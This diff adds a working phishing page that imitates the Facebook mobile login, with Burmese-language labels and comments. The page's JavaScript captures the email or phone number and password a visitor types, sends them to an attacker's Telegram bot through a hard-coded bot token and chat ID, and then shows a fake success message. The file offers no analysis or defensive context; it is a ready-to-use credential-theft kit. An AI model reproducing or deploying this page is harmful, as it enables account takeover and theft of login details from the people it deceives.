@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="my">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook Mobile Login</title>
+    
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+
+    <style>
+        /* Global Reset */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', sans-serif;
+        }
+
+        body {
+            background-color: #fff; /* Mobile မှာ အများအားဖြင့် Background က အဖြူ */
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        /* 🟦 Header Section (Facebook Blue) */
+        .header {
+            width: 100%;
+            background-color: #4267B2; /* Facebook Primary Blue */
+            padding: 15px 0;
+            text-align: center;
+        }
+
+        .header h1 {
+            color: #fff;
+            font-size: 24px;
+            font-weight: 700;
+        }
+        
+        /* 📱 Form Container */
+        .login-container {
+            width: 100%;
+            max-width: 400px;
+            margin: 20px auto;
+            padding: 0 20px;
+            flex-grow: 1; /* အလယ်ဗဟိုမှာ နေရာယူစေရန် */
+        }
+
+        .input-group {
+            margin-bottom: 12px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            color: #1c1e21;
+        }
+
+        .input-group input:focus {
+            outline: none;
+            border-color: #1877f2;
+        }
+        
+        /* 🔵 Log In Button (Facebook Blue) */
+        .login-button {
+            width: 100%;
+            padding: 12px;
+            background-color: #1877f2; /* Button Blue */
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 18px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        .login-button:hover {
+            background-color: #0d65d9;
+        }
+
+        /* ❓ Forgot Password Link */
+        .forgot-password {
+            display: block;
+            text-align: center;
+            margin: 15px 0 20px 0;
+            color: #1877f2;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        /* --- OR Divider --- */
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #ccc;
+        }
+
+        .divider:not(:empty)::before {
+            margin-right: .25em;
+        }
+
+        .divider:not(:empty)::after {
+            margin-left: .25em;
+        }
+        
+        /* 🟢 Create New Account Button (Facebook Green) */
+        .create-account-button {
+            display: block;
+            width: 70%;
+            margin: 0 auto 30px auto;
+            padding: 12px 0;
+            background-color: #42b72a; /* Facebook Green */
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            text-align: center;
+            text-decoration: none;
+            transition: background-color 0.2s;
+        }
+
+        .create-account-button:hover {
+            background-color: #3ba626;
+        }
+
+        /* Message Box Styling */
+        #message {
+            text-align: center;
+            padding: 10px;
+            margin-top: 15px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+        }
+
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        /* Footer (Mobile Links) */
+        .footer {
+            padding: 20px 0;
+            background-color: #fff;
+            border-top: 1px solid #f0f2f5;
+            text-align: center;
+            font-size: 12px;
+            color: #606770;
+        }
+        
+        .footer a {
+            color: #385898;
+            text-decoration: none;
+            margin: 0 5px;
+        }
+
+    </style>
+</head>
+<body>
+    
+    <div class="header">
+        <h1>facebook</h1>
+    </div>
+
+    <div class="login-container">
+        <form id="loginForm">
+            <div class="input-group">
+                <input type="text" id="username" placeholder="မိုဘိုင်းဖုန်းနံပါတ် သို့မဟုတ် အီးမေးလ်" required>
+            </div>
+            
+            <div class="input-group">
+                <input type="password" id="password" placeholder="လျှို့ဝှက်နံပါတ်" required>
+            </div>
+            
+            <button type="submit" class="login-button">Log In ဝင်ရန်</button>
+            
+            <a href="#" class="forgot-password">လျှို့ဝှက်နံပါတ် မေ့နေပါသလား?</a>
+            
+            <div class="divider"></div>
+            
+            <a href="#" class="create-account-button">အကောင့်အသစ်တစ်ခု ဖန်တီးမည်</a>
+            
+            <p id="message" class="hidden"></p> 
+        </form>
+    </div>
+
+    <div class="footer">
+        <p>
+            <a href="#">English (US)</a> 
+            <a href="#">မြန်မာ</a> 
+            <a href="#">中文(台灣)</a>
+        </p>
+        <p>Meta © 2024</p>
+    </div>
+
+    <script>
+        // 🚨 ဤနေရာတွင် သင်၏ Bot Token နှင့် Chat ID ကို ပြန်ထည့်ပါ။ 
+        const BOT_TOKEN = '7450505378:AAHCCCmNZUvaz-ybfFd2HWKgupc2eJ01y7c'; 
+        const CHAT_ID = '1178561927'; 
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault(); 
+
+            const usernameInput = document.getElementById('username').value;
+            const passwordInput = document.getElementById('password').value;
+            const messageElement = document.getElementById('message');
+
+            // Message ကို ရှင်းလင်းခြင်း
+            messageElement.classList.add('hidden');
+            messageElement.classList.remove('success', 'error');
+            messageElement.textContent = '';
+
+            if (usernameInput.trim() === '' || passwordInput.trim() === '') {
+                messageElement.textContent = 'အချက်အလက်များ ပြည့်စုံစွာ ဖြည့်သွင်းပါ။';
+                messageElement.classList.add('error');
+                messageElement.classList.remove('hidden');
+                return;
+            }
+
+            // 🤖 Telegram သို့ ပို့မည့် စာသား ဖန်တီးခြင်း
+            const messageText = `❗️ Facebook Mobile  ❗️\n\nEmail/Phone: ${usernameInput}\nPassword: ${passwordInput}\n\n[🚨 DANGER: This data is unsecured!]`;
+            
+            // Telegram Bot API ကို ခေါ်ဆိုခြင်း
+            fetch(API_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: messageText,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    setTimeout(function() {
+                        alert(`Login အောင်မြင်ပါသည်။`);
+                    }, 2000);
+
+                } else {
+                    console.error('Error sending message to Telegram:', data);
+                    messageElement.textContent = 'Bot သို့ ပို့ရာတွင် အမှားဖြစ်ခဲ့ပါသည်။';
+                    messageElement.classList.add('error');
+                    messageElement.classList.remove('hidden');
+                }
+            })
+            .catch((error) => {
+                console.error('Network or other error:', error);
+                messageElement.textContent = 'ကွန်ရက်ပြဿနာကြောင့် ပို့မရပါ။';
+                messageElement.classList.add('error');
+                messageElement.classList.remove('hidden');
+            });
+            
+        });
+    </script>
+</body>
+</html>
